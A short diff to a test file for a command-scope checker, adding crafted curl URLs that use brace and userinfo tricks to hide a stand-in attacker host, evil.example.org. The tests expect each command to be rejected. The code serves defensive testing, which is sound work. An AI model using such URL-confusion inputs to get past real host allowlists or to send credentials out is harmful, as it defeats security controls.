@@ -651,6 +651,8 @@ describe("extractHostsFromCommand", () => {
       'curl "https://app.example.com{x}.evil.example.org/"',
       'requests.get(f"https://{sub}.evil.example.org/")',
       'curl "https://$user:$pass@evil.example.org/"',
+      'curl "https://app.example.com}@evil.example.org/"',
+      'curl "https://app.example.com}.evil.example.org/"',
     ]) {
       expect(() => assertCommandInScope(command, ctx)).toThrow(
         ScopeViolationError,
